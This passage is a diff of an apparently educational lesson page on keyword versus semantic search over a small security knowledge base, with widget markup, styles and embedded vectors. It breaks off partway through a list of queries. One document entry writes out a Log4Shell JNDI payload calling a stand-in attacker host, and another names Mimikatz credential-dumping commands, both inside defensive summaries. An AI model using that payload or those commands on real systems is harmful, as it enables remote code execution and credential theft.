@@ -1,79 +1,233 @@
 {% extends "lesson_base.html" %}
 {% block content %}
-<div class="card">
-    <h3>Semantic Search: The Two-Phase Architecture</h3>
-    <p>A semantic search engine has two phases. The first runs once (offline indexing); the second runs every time a user searches (real-time query):</p>
-    <table class="info-table">
-        <thead><tr><th>Phase</th><th>When</th><th>What happens</th><th>Cost</th></tr></thead>
-        <tbody>
-            <tr><td><strong>Phase 1: Indexing</strong></td><td>Once, offline</td><td>Encode all documents into an embedding matrix (N x 384)</td><td>Slow (seconds to minutes)</td></tr>
-            <tr><td><strong>Phase 2: Query</strong></td><td>Every search</td><td>Encode query, compute cosine similarity, return top-k</td><td>Fast (milliseconds)</td></tr>
-        </tbody>
-    </table>
-    <p>Phase 2 is fast because all document embeddings are pre-computed. Only the single query needs encoding at search time.</p>
+<div class="card lk">
+    <h3>One question, two kinds of search</h3>
+    <p>A small knowledge base holds six security documents. Choose a question and compare what the two kinds of search find.</p>
+    <div class="lk-controls">
+        <div class="lk-seg" id="queries" role="group" aria-label="Question"></div>
+        <div class="lk-seg" id="fields" role="group" aria-label="What is searched">
+            <button type="button" aria-pressed="true">Text only</button>
+            <button type="button" aria-pressed="false">Title and text</button>
+        </div>
+    </div>
+    <div class="hf-two">
+        <div class="hf-left">
+        <section>
+            <span class="lk-label">Keyword search</span>
+            <p class="hf-words" id="words"></p>
+            <div class="hf-hits" id="hits"></div>
+        </section>
+        <div class="lk-result" id="verdict" role="status"></div>
+        </div>
+        <section>
+            <span class="lk-label">Semantic search</span>
+            <p class="hf-words">All six documents, ranked by similarity</p>
+            <div class="lk-bars" id="ranking"></div>
+        </section>
+    </div>
 </div>
 
-<div class="card">
-    <h3>Building the Index</h3>
-    <pre><code class="language-python">from sentence_transformers import SentenceTransformer
-
-model = SentenceTransformer("all-MiniLM-L6-v2")
-
-# Your security knowledge base
-documents = [
-    "Mimikatz extracts credentials from LSASS process memory",
-    "SSH brute force: repeated failed login attempts on port 22",
-    "DNS tunnelling encodes data in DNS query subdomains",
-    "Ransomware encrypts files and demands cryptocurrency payment",
-    "Phishing emails impersonate trusted senders to steal credentials",
-]
-
-# Phase 1: encode all documents (done once)
-doc_embeddings = model.encode(documents)
-# shape: (5, 384)</code></pre>
+<div class="card lk">
+    <h3>When should it say "nothing found"?</h3>
+    <p>Each dot is a question, placed by its score. Move the minimum so that good questions pass and off-topic ones do not. Click a dot to read its question.</p>
+    <div class="lk-cols" style="--min:360px">
+    <div class="lk-controls">
+        <label class="lk-ctl"><span>Minimum score</span><output id="minOut">0.40</output><input id="min" type="range" min="0" max="0.7" step="0.01" value="0.4"></label>
+    </div>
+    <div class="lk-stats">
+        <div class="lk-stat" id="kept"><span class="lk-label">Good answers shown</span><b></b><span>of 18 questions</span></div>
+        <div class="lk-stat" id="passed"><span class="lk-label">Wrong answers shown</span><b></b><span>to 8 off-topic questions</span></div>
+    </div>
+    </div>
+    <figure class="lk-fig hf-dots">
+        <div class="hf-lane"><span>18 questions the documents answer</span><div class="hf-plot" id="laneOn"></div></div>
+        <div class="hf-lane"><span>8 off-topic questions</span><div class="hf-plot" id="laneOff"></div></div>
+        <div class="hf-axis" id="axis" aria-hidden="true"></div>
+        <figcaption id="dotText">Upper row: score of the right document. Lower row: score of the best document.</figcaption>
+    </figure>
 </div>
 
-<div class="card">
-    <h3>Querying the Index</h3>
-    <pre><code class="language-python">from sklearn.metrics.pairwise import cosine_similarity
-import numpy as np
-
-def search(query, doc_embeddings, documents, k=3):
-    """Return top-k most relevant documents for a query."""
-    query_vec = model.encode([query])             # (1, 384)
-    scores = cosine_similarity(query_vec, doc_embeddings)[0]
-    top_k = np.argsort(scores)[::-1][:k]
-
-    for rank, idx in enumerate(top_k, 1):
-        print(f"{rank}. [{scores[idx]:.3f}] {documents[idx]}")
-
-search("how to detect credential dumping", doc_embeddings, documents)
-# 1. [0.380] Mimikatz extracts credentials from LSASS process memory
-# 2. [0.351] Phishing emails impersonate trusted senders to steal credentials
-# 3. [0.196] Ransomware encrypts files and demands cryptocurrency payment</code></pre>
-    <p>The search function found the Mimikatz document even though the query never mentioned "Mimikatz" or "LSASS". But look at the scores: the phishing sentence is close behind, and the third result does not fit at all. A search always returns its best matches, even when they do not answer the question. In the lab you use a minimum score to drop results that do not fit.</p>
-</div>
-
-<div class="card">
-    <h3>Why This Matters: The Retrieval Half of RAG</h3>
-    <p>What you just built is the retrieval component of a RAG (Retrieval-Augmented Generation) pipeline. In Lesson 4.4 on RAG, you will combine this retrieval mechanism with an LLM to generate grounded answers:</p>
-    <table class="info-table">
-        <thead><tr><th>Component</th><th>What it does</th><th>You built it in</th></tr></thead>
-        <tbody>
-            <tr><td>Sentence embeddings</td><td>Encode documents and queries as vectors</td><td>Step 2 (this lesson)</td></tr>
-            <tr><td>Semantic search</td><td>Find the most relevant documents for a query</td><td>Step 3 (this step)</td></tr>
-            <tr><td>Chunking</td><td>Split long documents into embeddable pieces</td><td>Lesson 4.4, Step 2</td></tr>
-            <tr><td>LLM generation</td><td>Answer the question using retrieved context</td><td>Lesson 4.4, Step 4</td></tr>
-        </tbody>
-    </table>
-</div>
+<style>
+.hf-two { display: grid; grid-template-columns: minmax(0, 1fr) minmax(0, 1.5fr); gap: 20px; }
+.hf-left { display: grid; grid-template-columns: minmax(0, 1fr); gap: 16px; grid-template-rows: auto 1fr; }
+.hf-hits { min-height: 60px; }
+.hf-two section { min-width: 0; padding: 18px 20px; border: 1px solid var(--border); border-radius: 16px; background: var(--panel); }
+.hf-two .hf-words { margin: 4px 0 14px; font-size: 14px; color: var(--text-dim); }
+.hf-two .lk-bar { grid-template-columns: minmax(120px, 270px) minmax(0, 1fr) 46px; font-size: 14.5px; }
+.hf-two .lk-bar:not(.is-good) { --tone: var(--neutral); color: var(--text-dim); }
+.hf-two .lk-bar.is-good { font-weight: 600; }
+.hf-hit { display: flex; gap: 10px; align-items: center; padding: 9px 0; font-size: 15px; font-weight: 600; color: var(--text); }
+.hf-none { font-size: 15px; color: var(--text-dim); }
+.hf-none b { display: block; font-family: var(--font-display); font-size: 30px; line-height: 1.1; letter-spacing: -0.03em; color: var(--text); }
+.hf-dots { justify-items: stretch; gap: 10px; }
+.hf-lane { display: grid; gap: 4px; }
+.hf-lane > span { font-size: 14px; font-weight: 600; color: var(--text); }
+.hf-plot { position: relative; height: 74px; border-radius: 10px; background: linear-gradient(90deg, transparent calc(var(--v) * 1%), color-mix(in srgb, var(--stage-accent) 12%, transparent) 0); border: 1px solid var(--border); }
+.hf-plot::after { content: ''; position: absolute; top: 0; bottom: 0; left: calc(var(--v) * 1%); border-left: 2px solid var(--stage-accent); }
+.hf-plot button { position: absolute; left: calc(var(--v) * 1%); top: calc(50% + var(--h) * 1px); width: 18px; height: 18px; margin: -9px 0 0 -9px; padding: 0; border: 2px solid var(--tone); border-radius: 50%; background: transparent; cursor: pointer; z-index: 1; }
+.hf-plot button.is-pass { background: var(--tone); }
+.hf-plot button:hover, .hf-plot button[aria-pressed="true"] { outline: 2.5px solid var(--text); outline-offset: 1.5px; }
+#laneOn { --tone: var(--good); }
+#laneOff { --tone: var(--bad); }
+.hf-axis { position: relative; height: 18px; font-size: 13px; color: var(--text-dim); font-variant-numeric: tabular-nums; }
+.hf-axis span { position: absolute; left: calc(var(--v) * 1%); transform: translateX(-50%); }
+.hf-axis span:first-child { transform: none; }
+.hf-axis span:last-child { transform: translateX(-100%); }
+.hf-dots > figcaption { min-height: 42px; text-align: left; max-width: none; }
+@media (max-width: 900px) { .hf-two { grid-template-columns: minmax(0, 1fr); } }
+@media (max-width: 700px) {
+    .hf-two .lk-bar { grid-template-columns: minmax(0, 1.4fr) minmax(0, 1fr) 40px; }
+    .hf-plot { height: 96px; }
+    .hf-plot button { width: 14px; height: 14px; margin: -7px 0 0 -7px; }
+}
+</style>
 {% endblock %}
 
 {% block security %}
-<div class="security-callout">
-    <strong>Cybersecurity tie-in:</strong> A semantic search engine over your organisation's threat intelligence
-    lets analysts query "how do we respond to credential dumping?" and get relevant runbooks, past incident reports,
-    and advisories -- even if those documents never use the exact phrase "credential dumping". Keep keyword search as well:
-    it is the better tool for exact strings such as CVE numbers, IP addresses and hashes.
+<div class="lk-note lk-sec"><i></i><b>Security angle</b>
+    <p>An analyst can search by meaning for a runbook. Indicators such as hashes, IP addresses and CVE numbers need the exact match of keyword search.</p>
 </div>
+{% endblock %}
+
+{% block scripts %}
+<script>
+(function () {
+    // Documents of the lab. Vectors of all-MiniLM-L6-v2, rounded and packed as signed bytes.
+    const DOCS = [
+        {"id": "log4shell", "title": "CVE-2021-44228 Log4Shell", "text": "Critical RCE in Apache Log4j2. Attack vector: inject ${jndi:ldap://attacker/x} into any logged field. No authentication required. Remediation: upgrade to 2.17.1+. Detection: outbound LDAP from app servers, jndi patterns in HTTP headers and User-Agent.", "t": "CycT0Tbw/QjtIwPoHj8bERkZBBPYKAP/8vQl1t7+KgPT+uADHfUl9/ES/Arb1f3fEO0M0DX759/ZEyk56AMZCgzhHQgYCvId+bscMtcPO8oUDvseAREOBCBbGRcgE+riCxH6JAMf9PEE0f79B/A0+e78EyM09Lz88PYD2gQh8gAKOvoV4d3k/vvs/O4f+Dby8/MNFfLuBQ0BLB4F/hXuFNUVDtsV5svZ4gvc6yXb0vkXB9QlFQL9DxX9/gD5CcbuBhMKyu8VMAEj897/EB4Z8voSEQsk4g/50jQiEfoE6QD3CvT8+PrwOfXXFdoJOhYO1u7r+jccJjIRAgwu2/cUBuzb1vcNP/8I2h4REdvS4AwTBOUHGAfg/xL8Bv8H2fQpEcv2+/HUHtLwEiLK/OoNBgEZ0/U1uvbxCejwLOAfGQD44gHzKhnFD/kLBDjlGOwC1ALRzOX01gf2BxQA+eXLJRfMvFQT5fgEz+D57wUQ8UYRzvX4/Qb3/v7lKe8l1//u", "tt": "By0QzDPy9wP2IAfbG0APDBcdBBrgM//99uwS3OL8JAzQBOYEH/wj+/YP+g7Z3fPbC+wKzzj92OTaFCMv7goZCv3fIREO/+kX8socNtcFTsMZFPcdAhsRBSlREgcVHOnlBw0DIAAi9/MG1wb/CukyCvbuFzAm9Lrt9vX/2/oN/wALPwoQ7+za/+7v8uMn/Dz96vUOCuzpBwz+JSP1BhXxGeURDt0U3NPd5hLl6yTW2PweBdQeDO38CRkE/fwCEMTmBwgNzt4PLQsd7Nz3ExwW5/YXCQgu6hD60DMZDwcB6AD6FPLzAPP/PPPLHuAOMxcXw+3i8EEcIjcM9Bkz3fkW/ujf1O4XMwcO0R3/CNji6Qgc+fAIFBPiBBAE+eoE7QEoGNLv++jPIdLlCyLE+uwHCQES3PE5w/fyB/fpKegbFgD+7/3pIxvMEvgLAzDsGvgDvwPWx+v13gfzARD+9NnRLxLFw10F6PkH2tn89A4P+jkY3fH7ARL2/ADZLOwszBH1"},
+        {"id": "mimikatz", "title": "Mimikatz Credential Theft", "text": "Extracts plaintext passwords and NTLM hashes from Windows LSASS memory. Techniques: sekurlsa::logonpasswords, lsadump::dcsync, Golden Ticket attacks. Detection: LSASS memory access by non-system processes (Sysmon Event 10). Mitigations: Credential Guard, disable WDigest, Protected Users group.", "t": "7BjJ3wkgJQj9EggBEeHgCvQa5O4L8eQR/hcI6hf8CukbDhH29RkQu+IQ7Bv6/QMJ4w8lBBgIxdH+8woX0g7qD/UU/hcS6MnX7Q8IP+zUA74VBf4lEynR/Sr8KOMS9B3o9gz0FwI9+OL2Chj/+94VLeftIOYI99AM5+kg7vL53ADqF9UT++AA2w4x4xEWzjMyB/LvGvAIE+Ij9eUJJRP+CdoIHfkO4yjXAOIQ2Pjd1SYuHA8I4/f14gL4Jk0DBvzz8swa7tYX8vUM/Nf7OjD6JSD7C/gA7ui17doJ6QMBwAAH6xrs5wLbBMH6FjYC9EcNMAzuC/4/COANE+o5Fx30LP7w3co08uf8IB/27e/jxQAJGjfeJBD8DgPlFOcR9s4QACr9EbD8L9nvBuXv5unp6R7tBREe3d77BtnR1zI/NQDk1RkECzKjAuMKJPjS4/8g6hX4+wYzLRMBFRsSGhLx/xvq2Dn06PAO2hToJ973+BMJ5+4K/TbW7/QBIB0aBwP5", "tt": "1SHP1QUkKQ0NEv4CG+3lBPIk7vgM5OMdCP8HAA73Bu4gCAYD/xL6uNkG7Bby/AIS5RAHBg0XweEMDRYN3hrnGvMS7BQg/97O7wgUPOzOAM8a9vIcEiTE9jDrG+sj8xXl8hH9Fgs9/uQRAyL1+eMKLeruHv38/dYN5+4O4Ar51gDcJdQL+N0A1hEm8B4b0jYmB/HoL/wPDfQO7u4GIxkEDdoPI/8Q0hnV99kJ7erV3SAxHwUD5Pnp5/v5J0P1/wL36rog6+Ao/AME98sBSCnyJxv/EwMB+e+35ugl6A4JuQD17hz18QnZC77xDCsR+j8MO/7j//5JB/0JGugxEST3KOUC588n/N/0FhT57vbf0gIWJSDWIwnyGgXmJuwdAsAk/RsID7b+Pf7u9Of33PfP5zHzBwwT2tD3/NbR4R4zLADt3RoPEiGZBOYZEPPd7egQ+xDv8/0nHxH+HyMlIgncBRTmzTr7798J5wr/K8719QUa7PQB+Dvp6fX7HxYbAgrv"},
+        {"id": "ransomware_response", "title": "Ransomware Incident Response Playbook", "text": "Phase 1 (0-30 min): Confirm indicators, identify Patient Zero, assess blast radius. Phase 2: Isolate via VLAN, do NOT shutdown. Disable accounts, block C2 at perimeter. Phase 3: Remove persistence, reset all credentials, patch initial access vector. Phase 4: Restore from clean backups, prioritise critical systems, monitor for re-infection.", "t": "6x/h6QoG6wXx+SYDEhri7//rHv4K8vMB7B8OGALeDR/l+RMMKBMTDw/c4gU0HuYHE9QR6OdF/OsI8QoS9wv6HBIOD/NLCM4RFfv3IwzhFPrs8Bkn6gnrAPb7DzEU+yoaBeIcFPa1/ufk0Svh8ej0HCXVICAIBBrqLcwcyh8vCQAMGuMi9xwH+h0N7wL14+jWC0XcESbVAfU5KfTx+ggEG70M4hnq8O758g4D8k3c0wz5BQcS+M/4JPrf6BAu78/5EvDT1Rz+3/8i6M72EDrm+tP74SwC6QkOnv8VCBQi+wAW///39iQbJhsdHwbw5eYZBecOMPUj5Sb2GQT2+/3v6wgc9BMdwxb8NhC2C+0eNgT8DvLZ9gD57frR3RP+8dYu8eoiHvr05DITzBnJxt3UBu7UwAkPAwsYG+vNBPIf/AAHADfk+RK2GvfuCxAB6SgU8Rbo6Nrh8P0QHSgLDAntC+wqtikXIR4Y/wrS/PXyzwbrt/oV8EL6KhriIxwHEtbk", "tt": "0Dzl6R0L5REOAgAJFvkA0unoEwIF/Rnj3CAlHPTuAxQWCQkeK/D5Fxb46xEHBu4r/9kG5+ZA1/7/DB3wDCXqKg8ZHQwbGe4HIhEZIgXm/QLhzRoaz/j29Szu9x4WDQoYDPMOCPHaF84F0yLl+PDtFCXENAfhHAL4V/f+tRgQCQD7BfITBQENEhU25+rx+rwJHRbWLTPnGOwaJwgHKPoMBsvp4Cf5+enz9gnq7DDT8+v4DgH3A9jbLvzu+BBK6wjY/PcH7wUN6QYv6MHrGPf/5da5+xDkHvT9xwIQ+P8DDgAh5uLjAS8FGwcW7wn77gJCHdoAC+AX6Sr8Aw0ZBB0Z4v4e6BItvAPeNQywG/cZJvr8B+rf/+Xy/+vM8/n1A84kB/weAAb//D0D2QsC4+3DACfHxijwBRkYBPnQ+QI+FwD89CMA9CmxGO7vE/IX8SAP7RXWzu0J8O45Bg4F+um7A9QQ6y0sIRscHQzP9Nnp1QcZyOMQykIYHO8BGRcI8s7v"},
+        {"id": "lateral_movement", "title": "Lateral Movement Detection", "text": "Detect lateral movement with: SMB authentication anomalies (Event 4624 type 3), unusual RDP connections, PsExec or WMI remote execution, Pass-the-Hash indicators. Baseline normal admin behaviour first. Alert on admin tools appearing on non-admin hosts.", "t": "Fefz+xr6DuwLFAgI/RHd9Pny+PHC19L+0/cN8fbu9AreFAzpPPsSwxjiDSHuFfjh3fr83Rky2P0X+ETlAurv9RoqE9Mi9wj4xQQJD/P6DL/1AOdCKBXWAARABQnj9ATt1/nuFggaFRQiDgfYDPbyEenvFQTtHdTfAwMM1A802QAH8v8JFRDuBRYH4SsasB3eGB3ILSPhCxE3AdsfMh3q9Mjr+Or57CTn39XU9uj0DwMEK8oFHBEQ2CcJChcoGuwI++bsHf8i8h0V8PG5zSD/AAb1HRr4+ufnpwsIBBFH3ADVBA0B2wcCGfL4GQvoCyUcGgEf+BMk8g0NKQoO6vcKPhIF++EKCQsHHzcYKc8azB/TLvoOExbuM+v+BPUf7v8ZCyUnHu8GJwnE4BEJEOzx7PDZ/fjrAdkZCgzP0d8tHgDDyRMEDzfwAPTo7OEC4hj8zRDX9gz7IwTT8+0e2Ob9Agzpz10I5BcB3wbNFvb39A4O2P8OAlv4Kv7dIB8R+swA", "tt": "D+T16xr9D/YHDAoL/BjZ7wYJ//HR1dr1xvcI8Prr+hPqFvXoOvUNxgTrEhr6GvPd2PwD1R9C0/gP+D3wDuT28RcZFMwq7wf10AICCf8AEbz1Ce4/LA/N/v06BgLe4v3Z3frtDRESERMiCgjWH/PrFOTvEg3rKd/S+PkI0xst0AAA9vkDDwr3BBAM8TUWvifSDxbKIyTXFg8/AdkbOxzp9r3qAeX16yDz4tLU6e33DA3+Jsz/GAIX6B4MBwsdDvMQ+d/tHw4h8RwR9vvBzigH+f3/Hh0G/evfpgUHCQRM4ADYEP8Dz/oXEvj5FArgCyAWFP0e9Q8g8A4NKw0Q7/YGPyUC+s8MAwwRIT0fKNQOzijSJfoSBBjxLucEBPcd8QgTDScrGfUCLBjX5BYJDu/x7ubMDAPuB90SDQHU2OwkFgC6zBr4/z/5A/bh4uUC4x8C2hHXAhTyIBXa7ucg2uAIEBTy4FoT6BYM2wO8FPn1/wAG5Q4T/lr5MAXaECQTAtr6"},
+        {"id": "phishing", "title": "Phishing Email Analysis", "text": "Identify phishing by checking: SPF/DKIM/DMARC alignment, sender domain age, URL redirect chains, attachment hashes against VirusTotal. Spear-phishing uses OSINT from LinkedIn and social media to target specific individuals.", "t": "7vAH7yDwD+sR9iAFHQ3u4dEl+t4HFQvz7+f48tgJIvnaDsr9CAkI7P29ABjgHOsj0wT17v4m1PLl2P0TE/8T+t8QCh4I5z7q1zgW//Da5/gWJAANJDALAeMpFwn77w/30gH0HcbsDrggHfETGhAX5vbeKevxJAzXOAAU89nW3wAfSBX0we/oFPwH9kAXOfojLikLEScA/Ron8/v87vrl/eH6R+oS5OLZ7/XwMwxE+/oAJA35FUDeDgfi//IC3fbW3LX01+YTCCbfNePYBCQVFPrVHwfhNf7g1AklCfEa/gDj9wEZ3woTCPH6EvP43PXyNPno7BIiAg4d8B347ARAOCz74AYVExb7/ScbCez0yykhIhEQD8HxDPDVBfj49RYk8toBDtT7HAH94ObJ8yD2ED3r+gXsECv96/b+Cdom8QANBALh4DEJHfnc+x7m3iH27tDi3xUX4/bp6BQv9uz1y+AZBmTl1AcV9RQLAOH96eMR4fgX5SjX9SgiER0kw/M5", "tt": "+fAK6C/oFuwZ/A0MEhjq9s0f9uII+xj56+/t/9UFJQLuFc0IERf56ePHCBHtFN8mwwLt5vwf4Pfl2wQLEfoM/uTxFCEE5BTr1U0dDfvx6wb8JPgMMikA9eQ2GgPy/B/1xvn9Kej0DrkdD+gVBv8d8QLgOOTqMRPuIwYX6OjT4wAYMhT/ue/eFwED71InMvwgNyEZBibxChQq8wX/7ATg99IGTPMU7+nl3fT3KAJAAfcYDBTlFjjbHxjdCwnx6QXO3rbozuITBxrxPO3M+SQOFf7cJwLeKP7z0QgP/fUcFwDd9voU6hUR8fT2AP3u3OLnK+7t+QAfAwcU/R3++gI4LR0M4Osg+hf2DT0aDv8DzEAYERUmG9D3D/vO+wjh9iIi9tMDDMv1JwXt3/nT6SH0GEHg9wHjDR30APET+tkY9gAJ6RHs3isPJ/rQ/yPe4Bv7/c7i8hgU3/AA5BA26t/5ydAM+134yAAZ7AwJ+NgI6+IX6/ob3CXc+TEKFxol3e4v"},
+        {"id": "network_segmentation", "title": "Network Segmentation for Defence", "text": "Segment networks to limit blast radius: DMZ for internet-facing services, separate VLAN for OT/ICS systems, isolated network for domain controllers. Implement zero-trust: verify every request, assume breach mentality. Microsegmentation with host-based firewall rules prevents lateral movement.", "t": "8BjiyPfbHSz6KwQf+AsH/hYMA+AkDAIIvgURFe7EKAkc8ejmHQf4/vEVC+oC++EH4uwR4vc8KNf3Jf74F+joDPUCDxUe9gr54xQHGyDxGfb/EAEE5Aba5ib++h0QGiDkAanvFRXZAfYTCiLmFx7uGwDs79AY+CQExvz8CCQ01gDyIbTtEwEZCwPm3Rcp+T7JIgEWBfLY//gz/+L/IBHOARYhI0bL2ALi8dHI8AoG3CvE7Akf++T/8vLbJU/98twcBNPz2BT96w4LHbQF6ScLA+YZ6R4f4vwDxA/n1C4tEQDVINkb/BAGE9AE/w8c/v/M/tUUDh8czAvjGsD95x7sBBTmJRseHxjSJgbvCfgFCiC3B7/s/AXsDwYQGhwkxPlGCBERGecCKT0o8svf2fD2Hf8R9SAYEBPx7+/Ox/sn/wD3APkFBhrv5iUSGv+zFw4c+vbvDd/+4h8z/QMPMx/sAf0w0ST2DgMG+eUV/tj38Pn/8AkfByAFCg7fE0IEA+4A", "tt": "9xzc1gTgHSH6JvMGARb+/A4SAuEWFQnwxAQREOnUJxQl+ufyJAoHFeYUDesE/+IH8+wD4fcyK8oNJQkQE+L2DAj6FSMX8AQP5BcDJygCHdUFDv4Q+xDb4TERABgFIxvi+Lj0IhXH/+YYDCHnDhH6G/Lq7M8a8yQS1AP/EDEf2QDyB8LqA+oW+Qbs1Rgp/0jIIwAACfjUDfc3Bej5Iw3MABYiKDbU5/jpAcbq9P/3zh/B7hMR+97rAu/jMjzz8N0V/dfj7Rju3wgWH78L4zIJAuEk5xgd9P/u0Qji1xs6GQDPMNok6Qr6G8gVBBES9/nK+usUAiEP0+zoHtD48yjr/w7dFx4oEhfdFxnqDfXuEy60AdAG//ruIAMGLRgXye03BgcCI+EANkYk+MfW2PT3MwQD2yMVEif489vVwwYsAgDyAQAHExPn5hf/GQasAfceCvTuDOnq2iw8/PADGgvcDwcr6Dn1Af8E7Nwn8NgL+fYI5iMZ/CD+HxHZDz37/efz"}
+    ];
+    const QUERIES = [
+        {"q": "how to stop credential theft", "want": "mimikatz", "p": "0yr5t/5JFOczB/fgIOHj6QMyFeQK5+khEwcTC+EQD+gADgnn9ioS2wDr7QEJAxkOBwH7FdEOuB9GNB3r+Cv+F9g+8xMYSAnV391FOdLjF/0T/fYi/TDh7ybAAu8h2wn06OUj6gAIBecw/z4CIwIhEAIBEjzkOtoQARfo7P7t9QDiN/j95uAW8vEi7xMc2goNEvgOIg0MPhHyzPP3/gYV/xMlI/EQ8P/u5ekD/AvgEAH3IOcA7QnQ5PrsDtnt+fr65sgH3e8LCRn22NbvGDIEMwn6Bf8CDwL8BQoi7g0R9wAFyDPw/xPe/MntIgsU9i4LDiDG/B0R+hTvEc8aCiTbEdgy3+UPGMcS9+4J1hbYCgYLOfPyK+71Jy7yMOkVEeg3HfABIukDA/0m0fzP3PPMDFLw8hjT/OnvFf/v4/8NHQAR8B0aBf7CKOX4BeAR8NnnDN8E8Pj3+vDW7B0sGA2i6BfvvwsLBtv+Bi4TEdsVBBAnF+7vDjL27fjY7Afy+P/d"},
+        {"q": "what should I do when ransomware hits?", "want": "ransomware_response", "p": "8CT83xT29g4QCO36CfYS9uoAC/zj8Qzv+DAb+/AU8NgUCgoZIPYFBzkFDxP3AhAvI9v/9d0d2PP6+TvIAzb2KN0mGjAVOxUGAzAVBADC6gbw1wL/Bz4l9TPfAQUfGvkS/fnrDAO+AOgbCyURC/cG/wIBE9jmHeHxPxjmxv0H/ADlEwb5BvEkOfsv7OsK8M8RH/jbHBvz9g3/7fEVHPAO/+wS0SfhBt/bCiDX/R4CCOXp9f3hARTJGArcLwYy2xzuDPc2//cHDwUTFMzm5rzzGO6zGQ/jK8b2DCrb5evS8wAC6P3Z6RrZGQb+8Scn+Bs1KOPw8M4V6w/7+hou/P4q5OcHBx0i3P7tABngKQb7DQb/CArxJenzDAvfDdYB+tUk8xglAQgO/E4O5uvhJ//27EHL+vLb8x/n+fjS2AE3HAD46iMU+zSwKOPUKN0V/Rnt3v7S0wIYA+AzzyUJ9gac9t0H4/UL/hoKOiju/ufs+P427/Hw/Tsa4O36BSzzswgL"},
+        {"q": "someone encrypted our file server, what now?", "want": "ransomware_response", "p": "6SsM8Qn/GgczGwhBCvTI3ND18f7Q5/ICJS4SCb7s8eQE/QH2LfcW3BXa+BnGJCPu7PnyF+4v09b9Byr9/SPxK/4zFA46AxDsDhsD6+/zBggo3R7Z6jsD9wvl+gYlLtb15gfl+9sdCK4kIjUIBvj43uQhBxLdLNER+CzjDdUc6AD5HekgCwAdENYbMPEg7vjp9O0VDQkzJyP/7PzsHOv0FBcNERtA2AAOGQUU/ufy/fjvJOv65xfnKSr9FQUR7QTT77gq3NsW5uk69vsmtPD66OnyDxfdM9IACvv/IA8AAADy/O8MOBrhIekCG/oz5RQgHvfi2+n4HREwFyQXF/cP3QP54xYl5ubU8REKHNvyDhX//gHsKdsDEfv+/wIvKBAa9Dzs6/whNPXd9B/s/O7dCjvq1R420TDg9+Xd1eAuMwDO6+sJJwLvFtvcF8Ub7xH/DP3r/gIN5fsNA+kg7DnD4RgL3AzF6usi+BkFHv729ffr6e7p/F0A7gsP5w/a5vn4"},
+        {"q": "DMARC", "want": "phishing", "p": "qdbn9w3pIjMjF+vV6wL26SAO7PO+I/sFBQ8JQei6EQVAFAHm9wD/2OYYGBDy/cwrCyAA9v8dIBoRBBUIEwTh9xH1Mx0t9dwJ9woN+/zFIuH5J+MA6wb7+RX1Ce3k68UGEQfqXwQe1+Lx3AcQ+RP+NMkUy+Ue4hHt8+fuI+bM9gAQ2QBD9gD489j1+Az6/AjpAhf5DAsj/ekQFg0saCXq6Q0LLxDS6wPq8vDO6/caCRcW8BfkCPLm//nrG0AAIu4gF8Dt8wTfAu4nOOf9IEfi6PgH5wEcCPL1vOLF7B4eHgDPBekWDhgFIQn+IgH0C+/5IMvHGg7k99/0FwNErQ83D/of7uXtBtb/D//5Je3q+xRIKN4HBgT9EBwXDicAMg0JF/3wBNQBOgPr6uvY4hT8EtrV4D8BBhANAAX35Br8+gACGOMA9APoBgBBKP3Q+A7//Qrv5wIAHdbu/hIoExAnDOrvAvXy//QgDi3zHdMe1ioDCuID/vX0L/sDxh4X49gt"},
+        {"q": "CVE-2021-44228", "want": "log4shell", "p": "xhf0+gwk8iXtDBbNCgXSBOjp+AffKNn35/7XHvjhKBoOB0Aa//ABEA7I4QUbBALrBgbr7//03BYQCgzeKQIEHebtEwPzxuP5zxMTHf7pPakL5+35AxgZ+zwNA+L9GOj3EPwGOAEE4gvp+y4l6OAKKP/XLCniERLGA+vV5KzZGgD2CxckGRr6EeH+7+YJ//oE/xrT4B7NCwkqChrNGgsZCRL+CAz07OX8HBn19yXnTCInJ8kGzeLU//4ZANAsNd26FfHr1CPo3wYa7A3Z7Af35cMf7/khDQsE/B0LAyUbBwD3Fu7uIPYNL+rxJPkREOsF0+HnBQskLSP2+CYAAQz4A9ZO79M+2gwj/QnpEOgSIuop5RX94zAUJRMb+tQiORT8RPjnDxDdCvPw2v+yAvv3/fD6/gX++Rf9/jTEEQcLCAAWHtQHNuXg9wYL+vzvBA8Aky3s3yfoGggL7QQV/tv+MAjlIyzfHQL3/OIaDhkB9fTh39jTGijiCQnnAQcj4w3o"},
+        {"q": "best pizza restaurants nearby", "want": "", "p": "DP/2GMUW7fYHwxf4BAwv0nn8JsrI5gT1BQgQGufz9BoFCwkuB9M9Fw0fHtkG6OL//ADjDSLvAvzi8QT6EuXnDdD67hHX1e8R6AIPDhfU2uQF1uQV/gQACxr9FRvA3+74+fHgHgYTFugYAy0mDhHkB+nq4epH5hX05yLjBfED1AD4FAT2NQgC2vb79t0Z7yMJEwXN0/zkFwPkBgwW9QMIDgIUFSLX/O8B6yTiEBoQ/A4V7v374Qvv+f4nFgQWPePbHfwM/golO/I3EfcPzwowBzH5/AII+BrI7RbQ5THs3QD92zD22g3k7uv75gBC8/5DJ+0IAwsI8zv8I9oot+/D9RUbC0nhCSA358kPTQn0+ODs+OX20CgLJOsw3cP8BA1HKA4W6P4R3ioH+Mb+E/vpCwT7zgEj5yfg+/jqPQbKAQAj8dcwA8rqAOwX8RAPCuUAFOUAI/MoHeYV/w78Kgr/3QnuC/nZ8evj5+nWFf0RDP/sI8wKDt8cDAgdKTX/Ew3z"}
+    ];
+    const ON = [
+        {"q": "which Log4j version fixes the remote code execution bug?", "d": "CVE-2021-44228 Log4Shell", "v": 0.554, "first": true},
+        {"q": "how do I spot a jndi injection attempt?", "d": "CVE-2021-44228 Log4Shell", "v": 0.511, "first": true},
+        {"q": "our Java app logs user input, are we at risk?", "d": "CVE-2021-44228 Log4Shell", "v": 0.382, "first": true},
+        {"q": "how are passwords stolen from Windows memory?", "d": "Mimikatz Credential Theft", "v": 0.597, "first": true},
+        {"q": "which event shows that LSASS was accessed?", "d": "Mimikatz Credential Theft", "v": 0.522, "first": true},
+        {"q": "what stops an attacker from reading NTLM hashes?", "d": "Mimikatz Credential Theft", "v": 0.43, "first": true},
+        {"q": "someone encrypted our file server, what now?", "d": "Ransomware Incident Response Playbook", "v": 0.051, "first": false},
+        {"q": "should we switch off infected machines?", "d": "Ransomware Incident Response Playbook", "v": 0.381, "first": true},
+        {"q": "in which order do we restore systems after an incident?", "d": "Ransomware Incident Response Playbook", "v": 0.35, "first": true},
+        {"q": "which log event shows an SMB login over the network?", "d": "Lateral Movement Detection", "v": 0.591, "first": true},
